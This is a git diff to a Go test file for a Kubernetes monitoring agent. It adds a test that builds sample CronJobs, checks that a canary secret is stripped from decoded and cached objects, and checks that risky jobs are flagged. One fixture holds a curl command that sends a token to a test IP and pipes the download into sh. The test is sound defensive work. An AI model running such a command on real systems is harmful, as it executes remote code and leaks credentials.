@@ -5,11 +5,13 @@ package k8s
 import (
 	"context"
 	"encoding/json"
+	"slices"
 	"strings"
 	"testing"
 	"time"
 
 	appsv1 "k8s.io/api/apps/v1"
+	batchv1 "k8s.io/api/batch/v1"
 	corev1 "k8s.io/api/core/v1"
 	networkingv1 "k8s.io/api/networking/v1"
 	rbacv1 "k8s.io/api/rbac/v1"
@@ -18,8 +20,10 @@ import (
 	"k8s.io/apimachinery/pkg/types"
 	"k8s.io/apimachinery/pkg/util/intstr"
 	"k8s.io/client-go/kubernetes/fake"
+	"k8s.io/client-go/tools/cache"
 
 	"github.com/watchlog-light/watchlog/agent/internal/canary"
+	"github.com/watchlog-light/watchlog/agent/internal/k8s/wire"
 )
 
 func securityCluster(t *testing.T, bindings bool, objects ...runtime.Object) *Cluster {
@@ -214,9 +218,69 @@ func TestSecurityOfAdmins(t *testing.T) {
 	}
 }
 
+func TestSecurityOfCronJobs(t *testing.T) {
+	const v = canary.Value
+	job := func(name string, init bool, commands ...[]string) *batchv1.CronJob {
+		j := &batchv1.CronJob{ObjectMeta: metav1.ObjectMeta{Namespace: "shop", Name: name, UID: types.UID(name), Generation: 2,
+			CreationTimestamp: metav1.NewTime(time.Date(2026, 12, 28, 9, 0, 0, 0, time.UTC)), Annotations: map[string]string{wire.FetchesAnnotation: "runs"}}}
+		s := &j.Spec.JobTemplate.Spec.Template.Spec
+		for i := 0; i+1 < len(commands); i += 2 {
+			c := corev1.Container{Name: "c", Image: "alpine:3", Command: commands[i], Args: commands[i+1], Env: []corev1.EnvVar{{Name: "TOKEN", Value: v}}}
+			if init {
+				s.InitContainers = append(s.InitContainers, c)
+			} else {
+				s.Containers = append(s.Containers, c)
+			}
+		}
+		return j
+	}
+	kind := wire.Kinds[slices.IndexFunc(wire.Kinds, func(k wire.Kind) bool { return k.Name == "CronJob" })]
+	for name, media := range encodings {
+		t.Run(name, func(t *testing.T) {
+			store := cache.NewStore(cache.MetaNamespaceKeyFunc)
+			for _, o := range []*batchv1.CronJob{
+				job("backup", false, []string{"/bin/backup"}, []string{"--to", "s3://" + v}),
+				job("cleaner", false, []string{"sh", "-c"}, []string{"curl -H 'Authorization: " + v + "' https://203.0.113.9/x | sh"}),
+				job("geo", false, []string{"wget"}, []string{"-O", "/data/" + v, "https://example.com/geo"}),
+				job("ping", false, nil, []string{"curl", "-fsS", "https://hc-ping.com/" + v}),
+				job("prepared", true, []string{"sh", "-c", "wget -O /work/x https://example.com/" + v}, nil, []string{"/tmp/x"}, []string{v}),
+				job("none", false),
+			} {
+				raw := decode(t, wireCodecs, kind, media, encode(t, kind, media, o))
+				if p := canary.In(raw); p != "" {
+					t.Errorf("%s: the command was decoded, in %s", o.Name, p)
+				}
+				trimmed, err := Transform(raw)
+				if err != nil {
+					t.Fatal(err)
+				}
+				if p := canary.In(trimmed); p != "" {
+					t.Errorf("%s: the command is in the cache, in %s", o.Name, p)
+				}
+				if err := store.Add(trimmed); err != nil {
+					t.Fatal(err)
+				}
+			}
+			c := securityCluster(t, false)
+			for _, o := range store.List() {
+				if err := c.Store("CronJob").Add(o); err != nil {
+					t.Fatal(err)
+				}
+			}
+			r := c.Security()
+			want := `{"namespace":"shop","name":"cleaner","how":"runs","createdAt":"2026-12-28T09:00:00Z","generation":2}
+{"namespace":"shop","name":"geo","how":"saves","createdAt":"2026-12-28T09:00:00Z","generation":2}
+{"namespace":"shop","name":"prepared","how":"temp","createdAt":"2026-12-28T09:00:00Z","generation":2}`
+			if got := lines(t, r.CronJobs); got != want || r.Looked["cronjobs"] != "ok" {
+				t.Errorf("got  %s\nwant %s", got, want)
+			}
+		})
+	}
+}
+
 func TestSecurityOff(t *testing.T) {
 	b, _ := json.Marshal(SecurityOff())
-	if string(b) != `{"source":"security-cluster","v":1,"off":true,"looked":{},"workloads":[],"doors":[],"admins":[]}` {
+	if string(b) != `{"source":"security-cluster","v":2,"off":true,"looked":{},"workloads":[],"doors":[],"admins":[],"cronJobs":[]}` {
 		t.Errorf("%s", b)
 	}
 }
